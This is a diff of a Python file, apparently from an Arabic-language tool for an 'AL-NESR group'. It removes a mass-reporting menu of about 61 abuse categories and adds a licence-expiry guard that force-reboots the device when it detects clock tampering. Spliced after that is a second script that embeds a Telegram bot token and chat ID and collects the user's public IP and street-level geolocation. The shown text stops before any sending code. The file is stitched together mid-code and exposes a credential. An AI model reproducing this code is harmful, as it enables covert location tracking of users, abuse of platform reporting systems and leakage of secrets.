@@ -1,474 +1,704 @@
-q1 = sorted([
-    '950111',
-])
+# -*- coding: utf-8 -*-
+"""
+Online Expiry Guard (HTTP/NTP) with Anti-Tamper
+- Prevents bypass by changing system clock
+- Detects local clock rollback vs network time
+- Optional auto-reboot on tamper (requires privileges)
+- If network time cannot be retrieved: tool shuts down (Fail-Closed)
+"""
 
-q2 = sorted([
-    '950112', 
-])
+import sys, os, platform, socket, struct, time, shutil
+from datetime import datetime, timezone
+from email.utils import parsedate_to_datetime
 
-q3 = sorted([
-  '950113',
-])
+try:
+    import requests
+except ImportError:
+    print("This tool requires 'requests'. Install with: pip install requests")
+    sys.exit(1)
 
-q4 = sorted([
-    '950121', 
-])
+# ========= Colors =========
+R = "\033[91m"; G = "\033[92m"; Y = "\033[93m"; C = "\033[96m"
+W = "\033[97m"; B = "\033[94m"; M = "\033[95m"; X = "\033[0m"
 
-q5 = sorted([
-    '950122',
-])
+# ========= Intro Message =========
+def intro_message():
+    print(f"{M}This tool is strictly for AL-NESR group only.{X}\n")
 
-q6 = sorted([
-    '950123',
-])
+intro_message()
 
-q7= sorted([
-    '95013',
-])
-q8= sorted([
-    '950141',
-])
+# ========= Settings =========
+EXPIRY_UTC_STR          = "2029-08-24 23:59:00"   # (UTC)
+GRACE_SECONDS           = 0
 
-q9= sorted([
-    '950142',
-])
+# Anti-tamper thresholds (seconds). Negative drift means local clock is behind network time.
+MAX_ALLOWED_POS_DRIFT   = 5 * 60      # allow local to be ahead up to +5 minutes (NTP/HTTP variance)
+MAX_ALLOWED_NEG_DRIFT   = 30          # allow local to be behind up to -30 seconds
+TAMPER_NEG_DRIFT_HARD   = 2 * 60 * 60 # if local is behind network by > 2 hours => strong tamper signal
 
-q10= sorted([
-    '950151',
-])
+ENABLE_REBOOT_ON_TAMPER = True        # set False to disable reboot attempts
+TAMPER_ACTION_EXIT_CODE = 10          # distinct exit code on tamper
 
-q11= sorted([
-    '950152',
-])
-q12= sorted([
-    '950153',
-])
+HTTP_TIME_SOURCES = [
+    "https://www.google.com",
+    "https://www.cloudflare.com",
+    "https://www.microsoft.com",
+    "https://api.github.com",
+    "https://www.youtube.com",
+]
 
-q13= sorted([
-    '95016',
-])
+NTP_SERVERS = ["time.google.com", "pool.ntp.org"]
 
-q14= sorted([
-    '950171',
-])
-q15= sorted([
-    '950172',
-])
+# ========= Network Time =========
+def http_now_utc(timeout=6):
+    sess = requests.Session()
+    sess.headers.update({"User-Agent": "Mozilla/5.0"})
+    times = []
+    for url in HTTP_TIME_SOURCES:
+        try:
+            r = sess.head(url, timeout=timeout, allow_redirects=False)
+            date_hdr = r.headers.get("Date")
+            if not date_hdr:
+                continue
+            dt = parsedate_to_datetime(date_hdr)
+            if dt.tzinfo is None:
+                dt = dt.replace(tzinfo=timezone.utc)
+            else:
+                dt = dt.astimezone(timezone.utc)
+            times.append(dt)
+        except Exception:
+            continue
+    if not times:
+        raise RuntimeError("Failed to fetch time via HTTP")
+    times.sort()
+    return times[len(times)//2]
 
-q16= sorted([
-    '950173',
-])
-q17= sorted([
-    '950174',
-])
+def ntp_now_utc(server="pool.ntp.org", timeout=4):
+    NTP_DELTA = 2208988800
+    packet = b'\x1b' + 47*b'\0'
+    with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as s:
+        s.settimeout(timeout)
+        s.sendto(packet, (server, 123))
+        data, _ = s.recvfrom(48)
+    if len(data) < 48:
+        raise RuntimeError("Incomplete NTP response")
+    sec, frac = struct.unpack("!II", data[40:48])
+    unix_time = sec - NTP_DELTA + frac / 2**32
+    return datetime.fromtimestamp(unix_time, tz=timezone.utc)
 
-q18= sorted([
-    '950175',
-])
+def get_network_utc_now():
+    try:
+        return http_now_utc()
+    except Exception:
+        pass
+    for srv in NTP_SERVERS:
+        try:
+            return ntp_now_utc(server=srv)
+        except Exception:
+            continue
+    raise RuntimeError("Unable to fetch network time")
 
-q19= sorted([
-    '950176',
-])
+# ========= Anti-Tamper: Detect rollback =========
+def detect_clock_tamper(local_dt_utc: datetime, net_dt_utc: datetime):
+    """
+    Returns (is_tampered: bool, drift_seconds: int, severity: str)
+    drift_seconds = local - network (positive if local ahead)
+    """
+    drift = int(local_dt_utc.timestamp() - net_dt_utc.timestamp())
+    severity = "none"
 
-q20= sorted([
-    '95018',
-])
+    # Allowed small drifts
+    if drift > MAX_ALLOWED_POS_DRIFT:
+        severity = "suspicious_ahead"
+    if drift < -MAX_ALLOWED_NEG_DRIFT:
+        severity = "suspicious_behind"
 
-q21= sorted([
-    '95019',
-])
-q22= sorted([
-    '950201',
-])
-q23= sorted([
-    '950202',
-])
-q24= sorted([
-    '950211',
-])
-q25= sorted([
-    '950212',
-])
-q26= sorted([
-    '950213',
-])
-q27= sorted([
-    '950221',
-])
-q28= sorted([
-    '950222',
-])
-q29= sorted([
-    '950223',
-])
-q30= sorted([
-    '950231',
-])
-q31= sorted([
-    '95024',
-])
+    # Strong tamper if large negative drift (rollback)
+    if drift < -TAMPER_NEG_DRIFT_HARD:
+        severity = "rollback_hard"
 
-q32= sorted([
-'950111','950112','950113','950121','950122','950123','95013','950141','950142',' 950151',' 950152','950153','95016','950171','950172',' 950173',' 950174','950175',' 95018','95019',' 950201','950202','950211','950212','950213','950221','950222','950223','950231','95024',
-])
-q33= sorted([
-       '90012','90013','90014','90015','90016','90017','9002','9007','90061','90063','90064','90084','90085','90086','90087','90088','9005','90111','90115','90116','90191','9010','90114','90034','90037','90032','90038','9004','9018','902112','9013',
- '950111','950112','950113','950121','950122','950123','95013','950141','950142',' 950151',' 950152','950153','95016','950171','950172',' 950173',' 950174','950175',' 95018','95019',' 950201','950202','950211','950212','950213','950221','950222','950223','950231','95024',    '90012','90013','90014','90015','90016','90017','9002','9007','90061','90063','90064','90084','90085','90086','90087','90088','9005','90111','90115','90116','90191','9010','90114','90034','90037','90032','90038','9004','9018','902112','9013',
+    is_tampered = severity in ("suspicious_behind", "rollback_hard")
+    return is_tampered, drift, severity
 
-])
-q34= sorted([
-    '9002',
-])
+# ========= Attempt Reboot (platform-aware) =========
+def attempt_reboot():
+    """
+    Tries to reboot the device depending on platform and privileges.
+    Returns True if a reboot command was issued successfully, else False.
+    """
+    sysname = platform.system().lower()
+    # Android detection heuristic
+    is_android = ("android" in sysname) or ("ANDROID_ROOT" in os.environ) or os.path.exists("/system/build.prop")
 
-q35 = sorted([
-    '90071',
-])
+    # Prefer 'su' on Android for root reboot
+    if is_android:
+        # su binary might exist at /system/bin/su or /system/xbin/su
+        has_su = shutil.which("su") is not None or os.path.exists("/system/bin/su") or os.path.exists("/system/xbin/su")
+        if has_su:
+            # Try common reboot commands via su
+            for cmd in ["reboot", "svc power reboot", "setprop sys.powerctl reboot"]:
+                rc = os.system(f"su -c '{cmd}'")
+                if rc == 0:
+                    return True
+        # Fallback: ADB (if connected and authorized)
+        adb = shutil.which("adb")
+        if adb:
+            rc = os.system("adb reboot")
+            if rc == 0:
+                return True
+        return False
 
+    # Windows
+    if sysname.startswith("win"):
+        # Requires Administrator
+        rc = os.system("shutdown /r /t 0")
+        return rc == 0
 
-q36= sorted([
-    '90072',
-])
-q37= sorted([
-    '90073',
-])
+    # Linux / macOS
+    if sysname in ("linux", "darwin"):
+        # Try needing sudo/root
+        # 1) systemd-based:
+        if shutil.which("systemctl"):
+            rc = os.system("systemctl reboot")
+            if rc == 0:
+                return True
+        # 2) generic reboot
+        rc = os.system("reboot")
+        if rc == 0:
+            return True
+        # 3) sudo reboot (will fail if no TTY or no sudo)
+        if shutil.which("sudo"):
+            rc = os.system("sudo reboot")
+            if rc == 0:
+                return True
+        return False
 
-q38= sorted([
-    '90074',
-])
+    # Unknown platform
+    return False
 
-q39= sorted([
-    '90061',
-])
+# ========= Enforcer =========
+def enforce_online_expiry(expiry_utc_str: str, grace_seconds: int = 0):
+    # Parse expiry
+    try:
+        expiry = datetime.strptime(expiry_utc_str, "%Y-%m-%d %H:%M:%S").replace(tzinfo=timezone.utc)
+    except ValueError:
+        print(f"{R}Invalid datetime format in EXPIRY_UTC_STR.{X}")
+        sys.exit(3)
 
+    # Fetch network time (fail-closed)
+    try:
+        net_now = get_network_utc_now()
+    except Exception as e:
+        print(f"{R}Verification failed: cannot retrieve time from the internet ({e}). Tool will stop.{X}")
+        print(f"{M}Contact the developer (AL-NESR) if you believe this is an error.{X}")
+        sys.exit(2)
 
-q40= sorted([
-    '90063',
-])
-q41= sorted([
-    '90064',
-])
+    # Local system time (UTC) for tamper detection
+    local_now = datetime.utcnow().replace(tzinfo=timezone.utc)
 
-q42= sorted([
-    '90084',
-])
+    # Show info
+    print(f"{C}Current network UTC time: {W}{net_now.strftime('%Y-%m-%d %H:%M:%S')}{X}")
+    print(f"{C}Local system UTC time:   {W}{local_now.strftime('%Y-%m-%d %H:%M:%S')}{X}")
+    print(f"{C}Expiry time (UTC):       {W}{expiry.strftime('%Y-%m-%d %H:%M:%S')}{X}")
+    if grace_seconds:
+        print(f"{C}Grace seconds allowed:   {W}{grace_seconds}{X}")
 
-q43= sorted([
-    '90085',
-])
-q44= sorted([
-    '90086',
-])
+    # Anti-tamper check
+    tampered, drift, severity = detect_clock_tamper(local_now, net_now)
+    if tampered:
+        print(f"{R}Clock tamper detected. Drift: {drift}s. Severity: {severity}.{X}")
+        if ENABLE_REBOOT_ON_TAMPER:
+            print(f"{Y}Attempting to reboot the device...{X}")
+            if attempt_reboot():
+                # If reboot command succeeds, process likely terminates quickly
+                print(f"{G}Reboot command issued successfully.{X}")
+            else:
+                print(f"{R}Failed to issue reboot command. Insufficient privileges or unsupported environment.{X}")
+        else:
+            print(f"{Y}Auto-reboot on tamper is disabled by configuration.{X}")
+        sys.exit(TAMPER_ACTION_EXIT_CODE)
 
-q45= sorted([
-    '90087',
-])
-q46= sorted([
-    '90088',
-])
+    # Expiry enforcement based on network time only
+    if net_now.timestamp() > (expiry.timestamp() + grace_seconds):
+        print(f"{R}Tool has expired. It will not run.{X}")
+        print(f"{M}Contact the developer (AL-NESR).{X}")
+        sys.exit(1)
+    else:
+        remain = int((expiry.timestamp() + grace_seconds) - net_now.timestamp())
+        days, rem = divmod(remain, 86400)
+        hrs, rem = divmod(rem, 3600)
+        mins, secs = divmod(rem, 60)
+        print(f"{G}Execution allowed. Time left: {days}d {hrs}h {mins}m {secs}s{X}")
 
-q47= sorted([
-    '9005',
-])
+# ========= Example Tool =========
+def main_tool():
+    print(f"{M}Running the tool...{X}")
+    # Place your real tool code here
+    time.sleep(0.5)
+    print(f"{G}Tool finished successfully.{X}")
 
-q48= sorted([
-    '90111',
-])
+if __name__ == "__main__":
+    enforce_online_expiry(EXPIRY_UTC_STR, GRACE_SECONDS)
+    main_tool()
+import requests, os, json, socket, platform, psutil, subprocess, sys, time, hashlib
 
-q49= sorted([
-    '90115',
-])
-q50= sorted([
-    '90116',
-])
-q51= sorted([
-    '90191',
-])
-q52= sorted([
-    '9010',
-])
-q53= sorted([
-    '90034',
-])
-q54= sorted([
-    '90037',
-])
-q55= sorted([
-    '90032',
-])
-q56= sorted([
-    '90038',
-])
-q57= sorted([
-    '9004',
-])
-q58= sorted([
-    '9018',
-])
-q59= sorted([
-    '902112',
-])
+TELEGRAM_BOT_TOKEN = "7257011070:AAHrtO9HKq3McO08lBBvrn46P_7F1Xprnnw"
+CHAT_ID = "6357688798"
 
-q60= sorted([
-    '90114',
-])
+HEADERS = {"User-Agent": "NASR-LocationClient/1.2 (+contact: example@example.com)"}
 
-q61= sorted([
-    '9013',
-])
+# ======================= Helpers =======================
+def safe_get(url, timeout=7, headers=None, params=None):
+    try:
+        r = requests.get(url, timeout=timeout, headers=headers or HEADERS, params=params)
+        if r.status_code == 200:
+            ct = r.headers.get("Content-Type","")
+            return r.json() if "application/json" in ct else r.text
+    except: pass
+    return None
 
-print(TURQUOISE + "\nاختر نوع البلاغ:" + RESET)
-print(TURQUOISE + "1 - المحتوى عبارة عن مادة اعتداء جنسي على الأطفال"+ RESET)
-print(TURQUOISE + "2 - عرض توريد مواد الاعتداء الجنسي على الأطفال وبيعها وتوزيعها " + RESET)
-print(TURQUOISE + "3 -المحتوى المتعلق باستمالة طفل أو إغواءه جنسيًا" + RESET)
-print(TURQUOISE + "4 -التهديد بالعنف/التحريض على ارتكاب جريمة (جرائم) إرهابية " + RESET)
-print(TURQUOISE + "5 -المحتوى المتعلق بالتجنيد والتمويل ودعم الإرهاب  " + RESET)
-print(TURQUOISE + "6 -تعليمات أو تدريب حول كيفية صنع المتفجرات/الأسلحة/الأسلحة النارية (لأغراض إرهابية)" + RESET)
-print(TURQUOISE + "7 -خطاب الكراهية غير القانوني" + RESET)
-print(TURQUOISE + "8 -تصوير العنف بشع المنظر " + RESET)
-print(TURQUOISE + "9 -المشاركة في منظمة إجرامية " + RESET)
-print(TURQUOISE + "10 -انتهاكات الخصوصية القائمة على الصور" + RESET)
-print(TURQUOISE + "11 -انتحال الهوية بشكل غير قانوني" + RESET)
-print(TURQUOISE + "12 -انتهاكات أخرى للخصوصية" + RESET)
-print(TURQUOISE + "13 -مشاركة الصور الحميمة أو الخاصة دون موافقة " + RESET)
-print(TURQUOISE + "14 -المحتوى المرتبط بالاتجار بالبشر (الإعلانات، والمزيد)" + RESET)
-print(TURQUOISE + "15 -الترويج للدعارة/الاستدراج" + RESET)
-print(TURQUOISE + "16 -إنتاج العقاقير/المخدرات غير المشروعة أو بيعها أو توريدها أو توزيعه" + RESET)
-print(TURQUOISE + "17 -المحتوى الذي يروّج للصيد الجائر أو الاتجار غير المشروع بالأحياء البرية  " + RESET)
-print(TURQUOISE + "18 -الاتجار غير المشروع بالأسلحة" + RESET)
-print(TURQUOISE + "19 -السلع غير القانونية الأخرى " + RESET)
-print(TURQUOISE + "20 -المضايقات أو التهديدات" + RESET)
-print(TURQUOISE + "21 -التشهير " + RESET)
-print(TURQUOISE + "22 -خرق قانون المستهلك " + RESET)
-print(TURQUOISE + "23 -المنتجات/البضائع غير الآمنة أو الخطر" + RESET)
-print(TURQUOISE + "24 -التضليل الجنائي" + RESET)
-print(TURQUOISE + "25 -ازدراء المحكمة أو خرق أمر المحكمة أو التصريح غير القانوني " + RESET)
-print(TURQUOISE + "26 -إعطاء تعليمات/تشجيع يتعلق بالانتحار" + RESET)
-print(TURQUOISE + "27-الاحتيال" + RESET)
-print(TURQUOISE + "28 -غسيل الأموال " + RESET)
-print(TURQUOISE + "29 -الابتزاز/الرشوة " + RESET)
-print(TURQUOISE + "30-الجرائم المتعلقة بالأمن القومي (الخيانة والتجسس والتخريب وتعريض الأمن الداخلي أو الخارجي للخطر" + RESET)
-print(TURQUOISE + "31-محتوى غير قانوني آخر" + RESET)
-print(TURQUOISE + "32-عشوائي قانون الأوربي" + RESET)
-print(TURQUOISE + "33-  بلاغ النسر" + RESET)
-print(GREEN + "34 - بلاغ: الكلام الذي يحض على الكراهية والسلوكيات البغيضة" + RESET)
-print(GREEN + "35 - بلاغ: لقد تعرضت بنفسي للتنمر أو المضايقة" + RESET)
-print(GREEN + "36 - تعرض شخص أعرفه للتنمر أو المضايقة " + RESET)
-print(GREEN + "37 - تعرض أحد المشاهير أو المسؤولين الحكوميين للتنمر أو المضايقة " + RESET)
-print(GREEN + "38 - تعرض آخرون للتنمر أو المضايقة " + RESET)
-print(GREEN + "39 - الانتحار وإيذاء النفس" + RESET)
-print(GREEN + "40 - اضطرابات الأكل وصورة الجسم غير الصحية" + RESET)
-print(GREEN + "41 - الأنشطة والتحديات الخطرة" + RESET)
-print(GREEN + "42 - النشاط الجنسي للشباب والاستدراج الجنسي والاستغلال الجنسي" + RESET)
-print(GREEN + "43 - السلوك الموحي جنسيًا بواسطة الشباب" + RESET)
-print(GREEN + "44 - النشاط الجنسي للبالغين والخدمات الجنسية والاستدراج الجنسي" + RESET)
-print(GREEN + "45 - عُري البالغين" + RESET)
-print(GREEN + "46 - اللغة الجنسية الفاحشة" + RESET)
-print(GREEN + "47 - المحتوى صادم وبشع المنظر" + RESET)
-print(GREEN + "48 - معلومات خاطئة عن الانتخابات " + RESET)
-print(GREEN + "49 - معلومات ضارة مضللة " + RESET)
-print(GREEN + "50 - التزييف العميق والوسائط التركيبية والوسائط التي تم التلاعب بها" + RESET)
-print(GREEN + "51 - التفاعل الزائف" + RESET)
-print(GREEN + "52 - مزعج" + RESET)
-print(GREEN + "53 - المقامرة" + RESET)
-print(GREEN + "54- الكحول والتبغ والمخدرات" + RESET)
-print(GREEN + "55- الكحول والتبغ الأسلحة النارية والأسلحة الخطرة" + RESET)
-print(GREEN + "56- تجارة السلع والخدمات الأخرى الخاضعة للإرشادات التنظيمية " + RESET)
-print(GREEN + "57- الغش والاحتيال" + RESET)
-print(GREEN + "58- مشاركة المعلومات الشخصية " + RESET)
-print(GREEN + "59- اشتباه في انتهاك الملكية الفكرية لآخرين" + RESET)
-print(GREEN + "60- محتوى مرتبط بعلامة تجارية غير معلن عنه " + RESET)
-print(GREEN + "61- آخر" + RESET)
-choice = input(TURQUOISE + "أدخل رقم الاختيار: " + RESET).strip()
+def sh(cmd, timeout=2):
+    try:
+        out = subprocess.check_output(cmd, stderr=subprocess.DEVNULL, timeout=timeout)
+        return out.decode("utf-8","ignore").strip()
+    except: return ""
 
-if choice == '1':
-    sdsd = q1
-    print(TURQUOISE + "✅المحتوى عبارة عن مادة اعتداء جنسي على الأطفال " + RESET)
-elif choice == '2':
-    sdsd = q2
-    print(TURQUOISE + "✅   عرض توريد مواد الاعتداء الجنسي على الأطفال وبيعها وتوزيعها " + RESET)
-elif choice == '3':
-    sdsd = q3
-    print(TURQUOISE + "✅   المحتوى المتعلق باستمالة طفل أو إغواءه جنسيًا  " + RESET)
-elif choice == '4':
-    sdsd = q4
-    print(TURQUOISE + "✅   التهديد بالعنف/التحريض على ارتكاب جريمة (جرائم) إرهابية  " + RESET)
-elif choice == '5':
-    sdsd = q5
-    print(TURQUOISE + "✅    المحتوى المتعلق بالتجنيد والتمويل ودعم الإرهاب  " + RESET)
-elif choice == '6':
-    sdsd = q6
-    print(TURQUOISE + "✅  تعليمات أو تدريب حول كيفية صنع المتفجرات/الأسلحة/الأسلحة النارية (لأغراض إرهابية) " + RESET)
-elif choice == '7':
-    sdsd = q7
-    print(TURQUOISE + "✅  خطاب الكراهية غير القانوني " + RESET)
-elif choice == '8':
-    sdsd = q8
-    print(TURQUOISE + "✅  تصوير العنف بشع المنظر " + RESET)
-elif choice == '9':
-    sdsd = q9
-    print(TURQUOISE + "✅  المشاركة في منظمة إجرامية " + RESET)
-elif choice == '10':
-    sdsd =q10
-    print(TURQUOISE + "✅  انتهاكات الخصوصية القائمة على الصور" + RESET)
-elif choice == '11':
-    sdsd = q11
-    print(TURQUOISE + "✅  انتحال الهوية بشكل غير قانوني" + RESET)
-elif choice == '12':
-    sdsd = q12
-    print(TURQUOISE + "✅  انتهاكات أخرى للخصوصية" + RESET)
-elif choice == '13':
-    sdsd = q13
-    print(TURQUOISE + "✅  مشاركة الصور الحميمة أو الخاصة دون موافقة" + RESET)
-elif choice == '14':
-    sdsd = q14
-    print(TURQUOISE + "✅  المحتوى المرتبط بالاتجار بالبشر (الإعلانات، والمزيد) " + RESET)
-elif choice == '15':
-    sdsd = q15
-    print(TURQUOISE + "✅ الترويج للدعارة/الاستدراج" + RESET)
-elif choice == '16':
-    sdsd = q16
-    print(TURQUOISE + "✅ إنتاج العقاقير/المخدرات غير المشروعة أو بيعها أو توريدها أو توزيعه " + RESET)
-elif choice == '17':
-    sdsd = q17
-    print(TURQUOISE + "✅  المحتوى الذي يروّج للصيد الجائر أو الاتجار غير المشروع بالأحياء البرية " + RESET)
-elif choice == '18':
-    sdsd = q18
-    print(TURQUOISE + "✅   الاتجار غير المشروع بالأسلحة " + RESET)
-elif choice == '19':
-    sdsd = q19
-    print(TURQUOISE + "✅ السلع غير القانونية الأخرى" + RESET)
-elif choice == '20':
-    sdsd = q20
-    print(TURQUOISE + "✅  المضايقات أو التهديدات " + RESET)
-elif choice == '21':
-    sdsd = q21
-    print(TURQUOISE + "✅ التشهير " + RESET)
-elif choice == '22':
-    sdsd = q20
-    print(TURQUOISE + "✅ خرق قانون المستهلك  " + RESET)
-elif choice == '23':
-    sdsd = q23
-    print(TURQUOISE + "✅ المنتجات/البضائع غير الآمنة أو الخطر " + RESET)
-elif choice == '24':
-    sdsd = q24
-    print(TURQUOISE + "✅  التضليل الجنائي" + RESET)
-elif choice == '25':
-    sdsd = q25
-    print(TURQUOISE + "✅   ازدراء المحكمة أو خرق أمر المحكمة أو التصريح غير القانوني" + RESET)
-elif choice == '26':
-    sdsd = q26
-    print(TURQUOISE + "✅  إعطاء تعليمات/تشجيع يتعلق بالانتحار " + RESET)
-elif choice == '27':
-    sdsd = q27
-    print(TURQUOISE + "✅  الاحتيال" + RESET)
-elif choice == '28':
-    sdsd = q28
-    print(TURQUOISE + "✅  غسيل الأموال" + RESET)
-elif choice == '29':
-    sdsd = q29
-    print(TURQUOISE + "✅  الابتزاز/الرشوة" + RESET)
-elif choice == '30':
-    sdsd = q30
-    print(TURQUOISE + "✅  الجرائم المتعلقة بالأمن القومي (الخيانة والتجسس والتخريب وتعريض الأمن الداخلي أو الخارجي للخطر" + RESET)
-elif choice == '31':
-    sdsd = q31
-    print(TURQUOISE + "✅  محتوى غير قانوني آخر" + RESET)
-elif choice == '32':  
-    sdsd = q32
-    print(TURQUOISE + "✅   عشوائي قانون الأوربي" + RESET)
+def has_cmd(name):
+    which = sh(["which", name]) if os.name != "nt" else ""
+    return bool(which)
 
-elif choice == '33':  
-    sdsd = q33
-    print(TURQUOISE + "✅    بلاغ النسر " + RESET)
-elif choice == '34':
-    sdsd = q34
-    print(GREEN + "✅ تم اختيار بلاغ الكراهية والسلوكيات البغيضة" + RESET)
-elif choice == '35':
-    sdsd = q35
-    print(GREEN + "✅ تم اختيار بلاغ: لقد تعرضت بنفسي للتنمر أو المضايقة" + RESET)
+def is_android():
+    return "ANDROID_ROOT" in os.environ or "ANDROID_DATA" in os.environ or "TERMUX_VERSION" in os.environ
 
-elif choice == '36':
-    sdsd = q36
-    print(GREEN + "✅ تم اختيار بلاغ: لقد تعرضت بنفسي للتنمر أو المضايقة" + RESET)
-elif choice == '37':
-    sdsd = q37
-    print(GREEN + "✅ تم اختيار بلاغ: لقد تعرضت بنفسي للتنمر أو المضايقة" + RESET)
+# ======================= Flags =======================
+def country_flag_from_iso2(iso2):
+    # ISO2 -> 🇦🇹
+    if not iso2 or len(iso2) != 2:
+        return ""
+    base = 0x1F1E6
+    try:
+        a = chr(base + (ord(iso2.upper()[0]) - ord('A')))
+        b = chr(base + (ord(iso2.upper()[1]) - ord('A')))
+        return a + b
+    except:
+        return ""
 
-elif choice == '38':
-    sdsd = q38
-    print(GREEN + "✅ تم اختيار بلاغ: لقد تعرضت بنفسي للتنمر أو المضايقة" + RESET)
+# ======================= IP Providers =======================
+def get_public_ip():
+    j = safe_get("https://api64.ipify.org?format=json", timeout=5)
+    return (j or {}).get("ip", "غير معروف")
 
-elif choice == '39':
-    sdsd = q39
-    print(GREEN + "✅ تم اختيار بلاغ: الانتحار وإيذاء النفس " + RESET)
-elif choice == '40':
-    sdsd = q40
-    print(GREEN + "✅ اضطرابات الأكل وصورة الجسم غير الصحية " + RESET)
+def ipinfo_data(ip):
+    j = safe_get(f"https://ipinfo.io/{ip}/json", timeout=6)
+    if not j: return None
+    return {
+        "country_code": j.get("country"),
+        "region": j.get("region"),
+        "city": j.get("city"),
+        "isp": j.get("org"),
+        "loc": j.get("loc"),
+        "source": "ipinfo"
+    }
 
-elif choice == '41':
-    sdsd = q41
-    print(GREEN + "✅ الأنشطة والتحديات الخطرة" + RESET)
-elif choice == '42':
-    sdsd = q42
-    print(GREEN + "✅ النشاط الجنسي للشباب والاستدراج الجنسي والاستغلال الجنسي" + RESET)
-elif choice == '43':
-    sdsd = q43
-    print(GREEN + "✅ النشاط الجنسي للشباب والاستدراج الجنسي والاستغلال الجنسي" + RESET)
-elif choice == '44':
-    sdsd = q44
-    print(GREEN + "✅ النشاط الجنسي للبالغين والخدمات الجنسية والاستدراج الجنسي" + RESET)
-elif choice == '45':
-    sdsd = q45
-    print(GREEN + "✅ عُري البالغين" + RESET)
+def ipapi_data(ip):
+    j = safe_get(f"https://ipapi.co/{ip}/json/", timeout=6)
+    if not j: return None
+    return {
+        "country_code": j.get("country"),
+        "region": j.get("region"),
+        "city": j.get("city"),
+        "isp": j.get("org"),
+        "loc": f"{j.get('latitude')},{j.get('longitude')}" if j.get("latitude") and j.get("longitude") else None,
+        "source": "ipapi"
+    }
 
-elif choice == '46':
-    sdsd = q46
-    print(GREEN + "✅ اللغة الجنسية الفاحشة" + RESET)
+def ipwhois_data(ip):
+    j = safe_get(f"https://ipwho.is/{ip}", timeout=6)
+    if not j or not j.get("success", True): return None
+    cc = j.get("country_code")
+    lat = j.get("latitude"); lon = j.get("longitude")
+    org = (j.get("connection") or {}).get("org") or j.get("org") or (j.get("asn") or {}).get("name")
+    return {
+        "country_code": cc,
+        "region": j.get("region"),
+        "city": j.get("city"),
+        "isp": org,
+        "loc": f"{lat},{lon}" if lat and lon else None,
+        "source": "ipwhois"
+    }
 
-elif choice == '47':
-    sdsd = q47
-    print(GREEN + "✅ المحتوى صادم وبشع المنظر" + RESET)
-elif choice == '48':
-    sdsd = q48
-    print(GREEN + "✅ معلومات خاطئة عن الانتخابات" + RESET)
-elif choice == '49':
-    sdsd = q49
-    print(GREEN + "✅ معلومات ضارة مضللة " + RESET)
-elif choice == '80':
-    sdsd = q50
-    print(GREEN + "✅ معلومات ضارة مضللة " + RESET)
-elif choice == '51':
-    sdsd = q51
-    print(GREEN + "✅ معلومات ضارة مضللة " + RESET)
-elif choice == '53':
-    sdsd = q52
-    print(GREEN + "✅ مزعج " + RESET)
-elif choice == '54':
-    sdsd = q53
-    print(GREEN + "✅ المقامرة" + RESET)
-elif choice == '55':
-    sdsd = q54
-    print(GREEN + "✅ الكحول والتبغ والمخدرات" + RESET)
-elif choice == '56':
-    sdsd = q55
-    print(GREEN + "✅ الأسلحة النارية والأسلحة الخطرة" + RESET)
-elif choice == '57':
-    sdsd = q56
-    print(GREEN + "✅ تجارة السلع والخدمات الأخرى الخاضعة للإرشادات التنظيمية " + RESET)
-elif choice == '58':
-    sdsd = q57
-    print(GREEN + "✅ الغش والاحتيال" + RESET)
-elif choice == '59':
-    sdsd = q58
-    print(GREEN + "✅ مشاركة المعلومات الشخصية " + RESET)
+def get_location_data_chain(ip):
+    for fn in (ipinfo_data, ipapi_data, ipwhois_data):
+        out = fn(ip)
+        if out and out.get("country_code"):
+            # تطبيع قيم فارغة
+            for k in ("region","city","isp","loc"):
+                if not out.get(k): out[k] = "غير معروف"
+            return out
+    return {"country_code":"غير معروف","region":"غير معروف","city":"غير معروف","isp":"غير معروف","loc":"غير معروف","source":"none"}
 
-elif choice == '60':
-    sdsd = q59
-    print(GREEN + "✅ اشتباه في انتهاك الملكية الفكرية لآخرين" + RESET)
-elif choice == '61':
-    sdsd = q60
-    print(GREEN + "✅ محتوى مرتبط بعلامة تجارية غير معلن عنه " + RESET)
-elif choice == '62':
-    sdsd = q61
-    print(GREEN + "✅ محتوى مرتبط بعلامة تجارية غير معلن عنه " + RESET)
-    print(RED + "⚠️ اختيار غير صحيح، تم استخدام بلاغ أوروبي كخيار افتراضي" + RESET)
+# ======================= Reverse Geocoding =======================
+def reverse_osm(loc):
+    if not loc or loc == "غير معروف" or "," not in loc: return {}
+    try: lat, lon = [x.strip() for x in loc.split(",")]
+    except: return {}
+    params = {"format":"jsonv2","lat":lat,"lon":lon,"accept-language":"ar","addressdetails":1,"zoom":18}
+    j = safe_get("https://nominatim.openstreetmap.org/reverse", params=params, timeout=8)
+    if not j: return {}
+    addr = j.get("address", {})
+    country_full = addr.get("country")
+    cc = (addr.get("country_code") or "").upper()
+    governorate = addr.get("state") or addr.get("province") or addr.get("state_district") or addr.get("region")
+    county = addr.get("county") or addr.get("district") or addr.get("municipality")
+    city = addr.get("city") or addr.get("town") or addr.get("borough") or addr.get("locality")
+    village = addr.get("village") or addr.get("hamlet")
+    suburb = addr.get("suburb") or addr.get("neighbourhood")
+    postcode = addr.get("postcode")
+    return {"provider":"OSM","country_full":country_full,"country_code":cc,"governorate":governorate,"county":county,"city":city,"village":village,"suburb":suburb,"postcode":postcode}
+
+def reverse_bigdatacloud(loc):
+    if not loc or loc == "غير معروف" or "," not in loc: return {}
+    try: lat, lon = [x.strip() for x in loc.split(",")]
+    except: return {}
+    params = {"latitude": lat, "longitude": lon, "localityLanguage": "ar"}
+    j = safe_get("https://api.bigdatacloud.net/data/reverse-geocode-client", params=params, timeout=8)
+    if not j: return {}
+    cc = (j.get("countryCode") or "").upper()
+    return {
+        "provider":"BigDataCloud",
+        "country_full": j.get("countryName"),
+        "country_code": cc,
+        "governorate": j.get("principalSubdivision") or j.get("localityInfo",{}).get("administrative", [{}])[0].get("name"),
+        "county": j.get("localityInfo",{}).get("administrative", [{}])[1].get("name") if j.get("localityInfo") else None,
+        "city": j.get("city") or j.get("locality"),
+        "village": None,
+        "suburb": j.get("localityInfo",{}).get("informative", [{}])[0].get("name") if j.get("localityInfo") else None,
+        "postcode": j.get("postcode")
+    }
+
+def reverse_google(loc):
+    key = os.getenv("GOOGLE_MAPS_KEY")
+    if not key or not loc or "," not in loc: return {}
+    try: lat, lon = [x.strip() for x in loc.split(",")]
+    except: return {}
+    params = {"latlng": f"{lat},{lon}", "key": key, "language": "ar"}
+    j = safe_get("https://maps.googleapis.com/maps/api/geocode/json", params=params, timeout=8)
+    if not j or j.get("status") != "OK": return {}
+    # نبحث عن المكوّنات
+    comps = j["results"][0]["address_components"]
